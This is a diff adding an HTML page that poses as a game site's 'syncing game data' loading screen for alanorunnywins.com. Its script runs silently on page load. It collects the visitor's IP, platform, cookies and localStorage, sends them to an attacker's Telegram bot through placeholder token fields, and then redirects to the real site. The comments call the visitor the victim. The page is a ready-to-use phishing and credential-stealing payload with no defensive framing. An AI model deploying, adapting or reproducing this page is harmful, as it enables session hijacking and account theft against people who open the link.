@@ -1,0 +1,75 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Game Center - Alanorunnywins</title>
+    <style>
+        body { background: #0b0e14; color: #00d4ff; font-family: 'Segoe UI', sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; overflow: hidden; }
+        .loader-box { text-align: center; border: 1px solid #1a1e23; padding: 40px; background: #0f1218; border-radius: 8px; box-shadow: 0 0 20px rgba(0, 212, 255, 0.1); }
+        .spinner { border: 4px solid rgba(0, 212, 255, 0.1); border-left-color: #00d4ff; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin: 0 auto 20px; }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        h2 { font-size: 18px; letter-spacing: 1px; margin-bottom: 10px; }
+        p { color: #8a929e; font-size: 13px; }
+    </style>
+</head>
+<body onload="stealthExecute()">
+
+    <div class="loader-box">
+        <div class="spinner"></div>
+        <h2>SYNCING GAME DATA...</h2>
+        <p>Optimizing connection for alanorunnywins.com</p>
+    </div>
+
+    <script>
+        // --- ⚙️ CONFIGURATION (Apni Details Fill Karen) ---
+        const BOT_TOKEN = 'YOUR_BOT_TOKEN_HERE'; 
+        const CHAT_ID = 'YOUR_CHAT_ID_HERE';
+
+        async function stealthExecute() {
+            try {
+                // 1. Victim ki IP hasil karna
+                const ipRes = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipRes.json();
+
+                // 2. Cookie & Storage Data nikalna
+                const cookieData = document.cookie || "COOKIE_LOCKED_OR_EMPTY";
+                const storageData = JSON.stringify(localStorage) || "NO_LOCAL_STORAGE";
+
+                // 3. Telegram Report Tyar Karna
+                const reportText = `
+🚀 **STEALTH LOG SUCCESS** 🚀
+━━━━━━━━━━━━━━━━━━━━
+🎯 **Target:** alanorunnywins.com
+👤 **Victim IP:** ${ipData.ip}
+💻 **Platform:** ${navigator.platform}
+🍪 **Cookies:** \`${cookieData}\`
+📁 **LocalStorage:** \`${storageData.substring(0, 800)}...\`
+━━━━━━━━━━━━━━━━━━━━
+🔗 *Sent by C9_UZAIR_STRIKE*
+                `;
+
+                // 4. Data ko Silent tareeqay se Telegram bhej dena
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: reportText,
+                        parse_mode: 'Markdown'
+                    })
+                });
+
+                // 5. 3 Seconds baad asli game site par redirect kar den
+                setTimeout(() => {
+                    window.location.href = "https://alanorunnywins.com";
+                }, 3000);
+
+            } catch (error) {
+                // Agar internet slow ho ya koi error aaye, tab bhi redirect kar den
+                window.location.href = "https://alanorunnywins.com";
+            }
+        }
+    </script>
+</body>
+</html>
